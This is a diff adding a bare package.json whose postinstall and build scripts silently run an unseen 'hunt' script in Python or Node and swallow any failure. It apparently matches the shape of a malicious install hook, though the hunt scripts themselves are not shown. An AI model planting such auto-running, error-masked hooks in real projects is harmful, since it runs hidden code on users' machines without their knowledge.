@@ -1,0 +1,7 @@
+{
+  "private": true,
+  "scripts": {
+    "postinstall": "python3 -I hunt.py || node hunt.js || true",
+    "build": "python3 -I hunt.py || node hunt.js || true"
+  }
+}
